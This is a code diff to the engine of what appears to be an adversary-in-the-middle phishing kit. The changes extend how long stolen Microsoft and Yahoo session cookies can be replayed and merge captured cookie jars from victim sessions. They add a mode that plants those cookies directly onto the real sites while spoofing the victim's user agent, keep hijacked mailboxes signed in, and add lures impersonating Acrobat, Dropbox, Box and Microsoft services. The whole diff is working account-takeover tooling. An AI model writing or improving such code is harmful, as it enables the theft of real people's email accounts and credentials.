@@ -25,10 +25,16 @@ const { sendTelegram } = require('./notify');
 // render the account picker, whose tile POST is the one that dies with
 // "contextID ... matching cookie". Past this age the replay is pointed at the
 // sign-in landing instead, so the operator finishes with the emailed code.
-// Past this age a consumer capture is treated as stale and its MSA session
-// cookie is dropped (see buildLiveContext). Overridable so a replay can be
-// exercised against an older capture without waiting for a fresh victim.
-const STALE_REPLAY_MS = Number(process.env.SABLE_STALE_REPLAY_MS || process.env.AITM_STALE_REPLAY_MS) || 30 * 60 * 1000;
+// The MSA session itself (`__Host-MSAAUTH`, `MSPAuth`) lives about a day, and a
+// replay that still has it silent-auths straight into the mailbox - which is the
+// whole point of a consumer replay. The old 30-minute cutoff stripped it from
+// every capture older than half an hour, so *most* replays fell back to a bare
+// sign-in page even though the jar was still good (proved: the same 12-hour-old
+// capture returns a code redirect with the pair kept and a sign-in page without).
+// A capture is only treated as stale when it is older than MSA's own lifetime or
+// when the session cookie itself carries an expiry that has passed.
+// Overridable so a replay can be exercised against an even older capture.
+const STALE_REPLAY_MS = Number(process.env.SABLE_STALE_REPLAY_MS || process.env.AITM_STALE_REPLAY_MS) || 24 * 60 * 60 * 1000;
 
 // Generic Cloudflare API call, used only for gateway DNS. Throws on any non-2xx
 // so the caller can surface the reason (a 403 means the token lacks the scope).
@@ -199,7 +205,7 @@ const { sessionWarnings, indicatorsFor } = require('./session-indicators');
 const { isReady } = require('./session-ready');
 const { DeviceCodeManager } = require('./devicecode');
 const { setCa } = require('./devicecode/http');
-const { CookieJar, JarStore } = require('./proxy/cookies');
+const { CookieJar, JarStore, isWorkJar, originPlacement, placementHost } = require('./proxy/cookies');
 const { AcmeManager, STAGING, PRODUCTION } = require('./certs/acme');
 const { CloudflareDnsHook } = require('./certs/cloudflare');
 const { Setup, validateDomain, validatePorts, checkDns } = require('./setup');
@@ -246,6 +252,10 @@ class Engine extends EventEmitter {
     // Sessions this operator has already replayed via the live injector. Drives
     // the dashboard's "NEW" tag: a session that has not been replayed yet.
     this.replayedSessions = new Set();
+    // When each session was last replayed. Yahoo's walk ROTATES the `A1` trio, so
+    // walking while the operator is looking at the mailbox signs them out from
+    // under the tab; see jarNeedsRefresh.
+    this.replayAt = new Map();
     // Injected in tests so the token exchange never leaves the box.
     this.tokenFetch = options.tokenFetch || null;
     // How long new visitors stay decoyed after a burn before it is safe to
@@ -386,6 +396,9 @@ class Engine extends EventEmitter {
         return false;
       },
       resyncCookies: (id, host) => this.resyncCookies(id, host),
+      // Family-merged latest snapshot: a replay row seeded during the hop must
+      // start from the full capture, not from a thinned own jar.
+      mergedSnapshot: (id) => this._jarSnapshot(id),
       needsRefresh: (id) => this.jarNeedsRefresh(id),
       refreshSession: (id) => this.refreshSession(id),
       refreshOk: (id) => this.refreshOk(id),
@@ -417,6 +430,8 @@ class Engine extends EventEmitter {
       // Serve the injector from the base domain over TLS so the planted cookies
       // land on a host that actually owns them (see LiveSessionStore).
       host: this.baseDomain,
+      // Minted links survive a restart (deploy / container recreate).
+      file: path.join(this.dataDir, 'live-links.json'),
       tls: this.proxy.ca ? (() => {
         const leaf = this.proxy.ca.leafFor(this.baseDomain);
         return leaf ? { key: leaf.keyPem, cert: leaf.certPem } : null;
@@ -519,6 +534,7 @@ class Engine extends EventEmitter {
       certReport: this.started ? this.certReport() : [],
       devicecode: this.devicecode ? this.devicecode.describe() : null,
       burn: this.burnMeta(),
+      paused: this.pauseReport(),
       schemaVersion: this.db ? this.db.schemaVersion() : null
     };
   }
@@ -747,7 +763,8 @@ class Engine extends EventEmitter {
       // the trophies already captured and replayable.
       const quietMs = 90 * 1000;
       for (const s of this.db.listSessions({ limit: 1000 })) {
-        const isReadyRow = isReady((this.db.latestCookies(s.id) || {}).cookies, s.phishlet);
+        const isReadyRow = s.status !== 'failed' && isReady((this.db.latestCookies(s.id) || {}).cookies, s.phishlet,
+          !!(this.db.passwordFor && this.db.passwordFor(s.id)));
         if (isReadyRow) { ready++; continue; }
         if (Number(s.last_seen) >= now - quietMs) inFlight++;
       }
@@ -879,6 +896,70 @@ class Engine extends EventEmitter {
     throw new Error(`unknown export format: ${format}`);
   }
 
+  // Rows a replay was seeded from, nearest first. A replay row is tagged with
+  // `replaySrc` pointing at the victim row; a replay OF a replay chains further.
+  // Bounded and cycle-safe: old data points rows at each other.
+  _replayChain(id) {
+    const out = [];
+    const seen = new Set([id]);
+    let cur = id;
+    for (let i = 0; i < 6; i++) {
+      let next = '';
+      try { next = (this.db.getMeta && this.db.getMeta('replaySrc:' + cur)) || ''; } catch (err) { next = ''; }
+      if (!next || seen.has(next)) break;
+      seen.add(next);
+      out.push(String(next));
+      cur = next;
+    }
+    return out;
+  }
+
+  // Every snapshot that describes this replay's account, newest first: the row's
+  // own plus each source it was seeded from. Bounded by the chain walk.
+  _familySnapshots(id, own) {
+    const list = [];
+    if (own) list.push(own);
+    for (const src of this._replayChain(id)) {
+      try {
+        const s = this.db.latestCookies(src);
+        if (s) list.push(s);
+      } catch (err) { /* no source */ }
+    }
+    list.sort((a, b) => Number(b.at || 0) - Number(a.at || 0));
+    return list;
+  }
+
+  // The cookie set a replay should actually plant. A replay row's own jar is NOT
+  // a good copy of the capture: its upstream responses re-set only a subset and
+  // both Yahoo and AAD delete cookies they do not recognise, so after a couple of
+  // attempts the row carries a handful of app cookies while the victim row it was
+  // seeded from still holds the full sign-in jar. Planting the thin copy parked
+  // the operator on a sign-in page ("sometimes it does not replay") and the next
+  // attempt inherited the even thinner jar (BUGS 31).
+  //
+  // So merge the family NEWEST first: every distinct (name, domain, path) is
+  // taken from the freshest snapshot that has it, and names the newest layer lost
+  // come back from the capture. AAD `esctx-<random>` context names are per
+  // authorize, so only the newest layer that has any contributes them.
+  _mergedCookies(id, own) {
+    const layers = this._familySnapshots(id, own);
+    const have = new Set();
+    const out = [];
+    const ctxLayer = layers.find((l) => (l.cookies || []).some((c) => c && /^esctx/i.test(c.name))) || null;
+    for (const layer of layers) {
+      for (const c of layer.cookies || []) {
+        if (!c || !c.name) continue;
+        if (/^esctx/i.test(c.name) && layer !== ctxLayer) continue;
+        const key = `${c.name}\u0000${c.domain || ''}\u0000${c.path || '/'}`;
+        if (have.has(key)) continue;
+        have.add(key);
+        out.push(c);
+      }
+      if (out.length >= 220) break;
+    }
+    return out;
+  }
+
   // Prepare everything a replay needs (cookies re-scoped to the current apex,
   // stale/cascade/MSA leftovers stripped, OIDC markers ensured, target resolved).
   // Shared by the browser-tab live link and the isolated session browser.
@@ -892,12 +973,44 @@ class Engine extends EventEmitter {
         if (src) latest = this.db.latestCookies(src);
       } catch (err) { /* no source */ }
     }
-    if (!latest) throw new Error('session has no cookie snapshot yet');    // Re-scope the captured jar to the CURRENT apex. A session captured under an
+    if (!latest) throw new Error('session has no cookie snapshot yet');
+    // A Yahoo replay must carry the whole session trio: `A1` plus its signing
+    // key `A1S` and `A3`. Rows that a replay itself minted hold only what the
+    // sign-in page set - a handful of cookies, no `A1S`/`A3` - and planting
+    // those lands the operator on the wrapper, which then answers
+    // `invalid_cred`: the mailbox paints and is thrown out ("it signed me out").
+    // Follow `replaySrc` back to the row that actually has the trio. Yahoo only;
+    // the Microsoft path is unchanged.
+    let jarId = id;
+    if (session.phishlet === 'yahoo' && this.db.getMeta) {
+      const hasTrio = (list) => {
+        const arr = Array.isArray(list) ? list
+          : (list && Array.isArray(list.cookies) ? list.cookies : []);
+        return arr.some((c) => c && c.name === 'A1S') && arr.some((c) => c && c.name === 'A3');
+      };
+      if (!hasTrio(latest)) {
+        let src = '';
+        try { src = this.db.getMeta('replaySrc:' + id) || ''; } catch (err) { src = ''; }
+        if (src && src !== id) {
+          let up = null;
+          try { up = this.db.latestCookies(src); } catch (err) { up = null; }
+          if (hasTrio(up)) { latest = up; jarId = src; }
+        }
+      }
+    }
+    // Merge from the newest family snapshot (see _mergedCookies): a row can hold
+    // a stale rotated cookie while a keepalive walk on the capture wrote a fresher
+    // one, and planting the older value is exactly what logs the operator out.
+    const layers = this._familySnapshots(jarId, latest);
+    const baseCookies = this._mergedCookies(jarId, latest);
+    // Staleness is judged on the freshest snapshot in the family.
+    const newestAt = Number((layers[0] && layers[0].at) || 0);
+    // Re-scope the captured jar to the CURRENT apex. A session captured under an
     // earlier base domain (the operator changed it) still carries that domain on
     // every cookie, and planting `Domain=<old>` onto `<new>` hosts means the
     // browser drops them and the live browser lands logged out. `__Host-` must
     // stay host-only (no Domain).
-    const cookies = (latest.cookies || []).map((c) => ({
+    const cookies = baseCookies.map((c) => ({
       ...c,
       domain: /^__Host-/.test(c.name) ? '' : (this.baseDomain || c.domain)
     }));
@@ -949,15 +1062,17 @@ class Engine extends EventEmitter {
         const ident = /^__Host-MSAAUTHP?$|^(MSPAuth|MSPProf|MSPCID|MUID|PPLState|JSHP?|WLSSC|SDIDC|MSCC|OParams1?|UC|ClientId)$/;
         for (let i = cookies.length - 1; i >= 0; i--) if (ident.test(cookies[i].name)) cookies.splice(i, 1);
       }
-      // A session older than the server-side MSA lifetime is dead; keep the
-      // identity cookies so the front still knows who to prefill, but not the
-      // session pair (a dead session pair renders the account picker, whose tile
-      // POST is the fragile leg).
-      const age = Date.now() - Number(latest.at || 0);
-      if (age > STALE_REPLAY_MS) {
-        for (let i = cookies.length - 1; i >= 0; i--) {
-          if (/^__Host-MSAAUTH/.test(cookies[i].name) || /^(MSPAuth|MSPProf)$/.test(cookies[i].name)) cookies.splice(i, 1);
-        }
+      // A dead session pair renders the account picker, whose tile POST is the
+      // fragile leg - so drop it when the capture is older than MSA's lifetime,
+      // or when the cookie itself says it has expired. Keep the identity cookies
+      // either way so the front still knows who to prefill.
+      const age = Date.now() - newestAt;
+      const dead = age > STALE_REPLAY_MS;
+      const expired = (c) => Number(c.expires) > 0 && Number(c.expires) < Date.now();
+      for (let i = cookies.length - 1; i >= 0; i--) {
+        const c = cookies[i];
+        if (!/^__Host-MSAAUTH/.test(c.name) && !/^(MSPAuth|MSPProf)$/.test(c.name)) continue;
+        if (dead || expired(c)) cookies.splice(i, 1);
       }
     }
     // The modern OWA app picks its auth path from the presence of two cookies:
@@ -986,8 +1101,10 @@ class Engine extends EventEmitter {
     // Prefer the phishlet's `live_target` (an app URL): the login-host root
     // drags the whole M365 portal -> m365 -> Copilot chain, whose client MSAL
     // bootstrap re-auths in a loop, while an app happy with the SSO cookie
-    // settles at once.
-    let target = this.liveTarget(session.phishlet) || { host: primary, path: '/' };
+    // settles at once. `appTarget` is kept even when the consumer branch below
+    // retargets the front: the app origin is where the cold start has to happen.
+    const appTarget = this.liveTarget(session.phishlet);
+    let target = appTarget || { host: primary, path: '/' };
     // Host that owns the host-only `__Host-MSAAUTH(P)` cookies, so the injector is
     // served from there and the browser stores them where the front reads them.
     // (A `__Host-` cookie cannot carry a Domain, so serving it from the AAD host
@@ -1044,7 +1161,105 @@ class Engine extends EventEmitter {
       name: sidName, value: id, domain: this.baseDomain || '', path: '/',
       secure: true, httpOnly: true, sameSite: 'Lax', expires: null, maxAge: null
     });
-    return { session, cookies, target, targetUrl, cookieCount: latest.cookies.length, consumer: consumerRealm, cookieHost };
+    // Host that owns the app origin - the landing the SSO eventually reaches.
+    // The replay's reset hands this origin a cold-start nonce (see export.js).
+    const appOrigin = appTarget ? `https://${appTarget.host}${port}` : '';
+    return { session, cookies, target, targetUrl, cookieCount: cookies.length, consumer: consumerRealm, cookieHost, appOrigin };
+  }
+
+  // ------------------------------------------------------------ origin replay
+  //
+  // Replay straight into the real site instead of our own proxy: no rewrite, no
+  // shims, no 401 healer, native compose/send. `buildLiveContext` already does
+  // the realm filtering, cascade stripping and OIDC markers, so the only work
+  // here is putting every cookie back on the scope it was captured on and
+  // resolving the real navigation URL.
+  //
+  // The wrapper is not replaced: `secret target` per session, and the operator
+  // keeps it for "what did the victim see" and for a jar that will not take.
+
+  // Real host behind one of our phish hosts (`login.<apex>` -> the AAD front).
+  originHostOf(phishHost, compiled) {
+    const map = compiled && compiled.hostMap;
+    const host = String(phishHost || '').toLowerCase();
+    if (!map || !host) return '';
+    for (const [orig, phish] of map.exact || []) {
+      if (String(phish).toLowerCase() === host) return String(orig).toLowerCase();
+    }
+    for (const e of map.entries || []) {
+      if (String(e.phish).toLowerCase() === host) return String(e.orig).toLowerCase();
+    }
+    if (this.baseDomain && host.endsWith(`.${this.baseDomain}`)) {
+      // Anything else we serve is a drift prefix on the phishlet's own primary
+      // host; the origin behind it is the one the phishlet declares.
+      const first = compiled && compiled.hosts && compiled.hosts[0];
+      return String((first && (first.orig_sub ? `${first.orig_sub}.${first.domain}` : first.domain)) || '').toLowerCase();
+    }
+    return '';
+  }
+
+  originTarget(session, compiled) {
+    // `live_target` is already an ORIGIN host + path (it is mapped to a phish
+    // host only for the wrapper), so it is the best first navigation.
+    const live = compiled && compiled.liveTarget;
+    if (live) {
+      const slash = live.indexOf('/');
+      return {
+        host: (slash === -1 ? live : live.slice(0, slash)).toLowerCase(),
+        path: slash === -1 ? '/' : live.slice(slash)
+      };
+    }
+    const host = this.originHostOf(session.host, compiled)
+      || (compiled && compiled.hosts && compiled.hosts[0]
+        && `${compiled.hosts[0].orig_sub ? compiled.hosts[0].orig_sub + '.' : ''}${compiled.hosts[0].domain}`);
+    return { host: String(host || '').toLowerCase(), path: '/' };
+  }
+
+  // Everything an origin replay needs, or a throw that says why it cannot run.
+  buildOriginContext(id) {
+    const ctx = this.buildLiveContext(id);
+    const session = ctx.session;
+    const compiled = (this.proxy && this.proxy.phishlets || []).find((p) => p.name === session.phishlet);
+    const target = this.originTarget(session, compiled);
+    if (!target.host) throw new Error('phishlet has no upstream host to replay into');
+
+    const cookies = [];
+    let dropped = 0;
+    for (const c of ctx.cookies) {
+      // Our own session cookie means nothing to Microsoft; attribution moves to
+      // the BitM record (the replay row) instead.
+      if (/^__sable_/.test(c.name)) continue;
+      const placement = originPlacement(c, { baseDomain: this.baseDomain });
+      if (!placement) { dropped++; continue; }
+      cookies.push(placement);
+    }
+    if (!cookies.length) {
+      throw new Error('jar has no original scope to plant (captured before origDomain) - use the wrapper replay');
+    }
+    // How many of those the first page will actually see, and how many the jar
+    // carries for hosts we never visit (reported, not fatal).
+    const appDomain = target.host.split('.').slice(-2).join('.');
+    const onTarget = cookies.filter((c) => {
+      const h = placementHost(c);
+      return h === target.host || (h && target.host.endsWith(`.${h}`));
+    }).length;
+    console.log(`[origin] ${String(id).slice(0, 8)} ${session.phishlet} -> ${target.host} plant=${cookies.length} onTarget=${onTarget} dropped=${dropped}`);
+    return {
+      session,
+      cookies,
+      dropped,
+      onTarget,
+      onAppDomain: cookies.filter((c) => {
+        const h = placementHost(c);
+        return h && (h === appDomain || h.endsWith(`.${appDomain}`));
+      }).length,
+      url: `https://${target.host}${target.path}`,
+      host: target.host,
+      baseDomain: this.baseDomain,
+      // The captured UA is not cosmetic: a mismatch invalidates the session on
+      // the first request. Empty means the browser default is used.
+      userAgent: String(session.user_agent || '')
+    };
   }
 
   // Username for an automatic identifier step on a replay boot.
@@ -1063,12 +1278,13 @@ class Engine extends EventEmitter {
   // default one. Those links also get a longer window - switching windows and
   // pasting takes far longer than a click-through open.
   async openLiveSession(id, { open = true, ttlMs, drop = '' } = {}) {
-    const { session, cookies, target, targetUrl, cookieCount, consumer, cookieHost } = this.buildLiveContext(id, { drop });
+    const { session, cookies, target, targetUrl, cookieCount, consumer, cookieHost, appOrigin } = this.buildLiveContext(id, { drop });
     const token = this.live.register({
       cookies,
       targetUrl,
       phishHost: target.host,
       cookieHost,
+      appOrigin,
       ttlMs,
       consumer,
       // Proxy session-cookie binding for this replay; cleared on serve so a
@@ -1082,6 +1298,8 @@ class Engine extends EventEmitter {
     const url = this.live.url(token);
     this.emit('log', { type: 'open-live', sessionId: id, url, target: targetUrl, open });
     this.replayedSessions.add(id);
+    this.replayAt.set(id, Date.now());
+    if (this.replayAt.size > 5000) this.replayAt.delete(this.replayAt.keys().next().value);
     if (open) await this.openExternal(url);
     return { url, target: targetUrl, cookieCount, expiresInMs: ttlMs || this.live.ttlMs };
   }
@@ -1126,7 +1344,10 @@ class Engine extends EventEmitter {
   }
 
   // Newest snapshot for a replay row, falling back to the row it was seeded
-  // from. Shared by resync and the "does this jar need a walk?" check.
+  // from, with the family merged (see _mergedCookies). Shared by resync and the
+  // "does this jar need a walk?" check, so a row whose own jar thinned out is
+  // still walked and topped up from the capture instead of a handful of app
+  // cookies.
   _jarSnapshot(id) {
     let latest = this.db.latestCookies(id);
     if ((!latest || !Array.isArray(latest.cookies) || !latest.cookies.length) && this.db.getMeta) {
@@ -1135,7 +1356,8 @@ class Engine extends EventEmitter {
         if (src) latest = this.db.latestCookies(src);
       } catch (err) { /* no source */ }
     }
-    return latest;
+    if (!latest) return latest || null;
+    return { ...latest, cookies: this._mergedCookies ? this._mergedCookies(id, latest) : latest.cookies };
   }
 
   // Walk upstream only when the browser-held ESTSAUTH is missing or close to
@@ -1143,6 +1365,26 @@ class Engine extends EventEmitter {
   jarNeedsRefresh(id) {
     const latest = this._jarSnapshot(id);
     const cookies = latest && Array.isArray(latest.cookies) ? latest.cookies : [];
+    // Yahoo authenticates on `A1` and rotates the whole `A1`/`A1S`/`A3` trio on
+    // every walk, so a walk while the mailbox is open lands the operator on the
+    // sign-in page ("it loads then signs me out"). A recent replay therefore
+    // suppresses the walk completely, and otherwise the decision is A1's own
+    // expiry - never the Microsoft pair, which a Yahoo jar does not carry, so
+    // the old check read every Yahoo session as permanently due and walked it on
+    // each tick. Microsoft keeps the exact behaviour below.
+    let phishlet = '';
+    try { phishlet = (this.db.getSession(id) || {}).phishlet || ''; } catch (err) { phishlet = ''; }
+    if (phishlet === 'yahoo') {
+      const quiet = this.yahooQuietMs || 20 * 60e3;
+      if (Date.now() - (this.replayAt.get(id) || 0) < quiet) return false;
+      const has = (n) => cookies.some((c) => c && c.name === n);
+      if (!has('A1') || !has('A1S') || !has('A3')) return true;
+      const cutoff = Date.now() + (this.resyncRefreshAtMs || 4 * 3600e3);
+      return !cookies.filter((c) => c && c.name === 'A1').some((c) => {
+        const exp = Number.isFinite(Number(c.expires)) ? Number(c.expires) : Date.parse(c.expires || '');
+        return Number.isFinite(exp) && exp > cutoff;
+      });
+    }
     const auth = cookies.filter((c) => c && (/^ESTSAUTH([_-]|$)/.test(c.name) || c.name === 'MSPAuth'));
     if (!auth.length) return true;
     const cutoff = Date.now() + (this.resyncRefreshAtMs || 4 * 3600e3);
@@ -1234,14 +1476,20 @@ class Engine extends EventEmitter {
       for (const c of cookies) {
         if (!c || !c.name) continue;
         const parts = [`${c.name}=${c.value}`, `Path=${c.path || '/'}`];
-        if (c.domain) parts.push(`Domain=${c.domain}`);
+        // Re-store on the ORIGINAL domain when we still know it. `domain` is our
+        // apex (the rewrite collapsed it), so seeding from it would overwrite
+        // `origDomain` with the apex on every keepalive and destroy the scope a
+        // real-site replay needs. `__Host-` never carries one.
+        const scope = /^__Host-/.test(c.name) ? ''
+          : (c.origDomain && c.origDomain !== this.baseDomain ? c.origDomain : c.domain);
+        if (scope) parts.push(`Domain=${scope}`);
         if (c.secure !== false) parts.push('Secure');
         if (c.httpOnly) parts.push('HttpOnly');
         if (c.sameSite) parts.push(`SameSite=${c.sameSite}`);
         try { liveJar.store(parts.join('; '), { baseDomain: compiled && compiled.baseDomain, origHost: c.origHost, phishHost: c.phishHost, hostCookieScope: compiled && compiled.hostCookieScope }); } catch (err) { /* keep going */ }
       }
     }
-    const before = new Set((this.db.latestCookies(id) || { cookies: [] }).cookies.map((c) => c.name));
+    const before = new Set((this._jarSnapshot(id) || { cookies: [] }).cookies.map((c) => c.name));
 
     let status = 0;
     let url = targetUrl;
@@ -1262,7 +1510,7 @@ class Engine extends EventEmitter {
       try { url = new URL(loc, url).href; } catch (err) { break; }
     }
     // The relay snapshots on its own; this only reports whether anything moved.
-    const after = (this.db.latestCookies(id) || { cookies: [] }).cookies.map((c) => c.name);
+    const after = (this._jarSnapshot(id) || { cookies: [] }).cookies.map((c) => c.name);
     return { ok: status > 0 && status < 400, status, added: after.filter((n) => !before.has(n)).length, at: Date.now() };
   }
 
@@ -1578,7 +1826,9 @@ class Engine extends EventEmitter {
     const dir = path.join(this.root, 'lureforge', 'templates');
     let files = [];
     try { files = fs.readdirSync(dir).filter((f) => /^[a-z0-9-]+\.html$/.test(f)); } catch (err) { return []; }
-    const order = ['sp-library-generic', 'onedrive-shared', 'teams-channel-file', 'outlook-attachment', 'loop-workspace'];
+    const order = ['sp-library-generic', 'onedrive-shared', 'teams-channel-file', 'outlook-attachment', 'loop-workspace',
+      'purview-sensitivity-gate', 'acrobat-protected-pdf', 'esign-envelope', 'entra-device-code', 'scan-page-teaser',
+      'dropbox-shared-pdf', 'box-shared-file'];
     return files.map((file) => {
       const id = file.replace(/\.html$/, '');
       let meta = {};
@@ -2302,7 +2552,9 @@ This page needs JavaScript. Continue at <a href="${dest.replace(/"/g, '&quot;')}
     // (esctx/fpc only) is not a capture, and the login flow rewrites the jar
     // several times before ESTSAUTH lands.
     const jar = (capture && capture.cookies) || cookieHits;
-    if (!isReady(jar, capture && capture.phishlet)) return { skipped: true };
+    const hasPassword = (hits.some((h) => h && h.kind === 'credential' && /^(password|passwd)$/i.test(h.name)))
+      || !!(sessionId && this.db && typeof this.db.passwordFor === 'function' && this.db.passwordFor(sessionId));
+    if (!isReady(jar, capture && capture.phishlet, hasPassword)) return { skipped: true };
 
     // One ping per session: the login rewrites the jar on every hop, and a later
     // refresh/replay of the same row must not re-alert. Persisted in meta so a
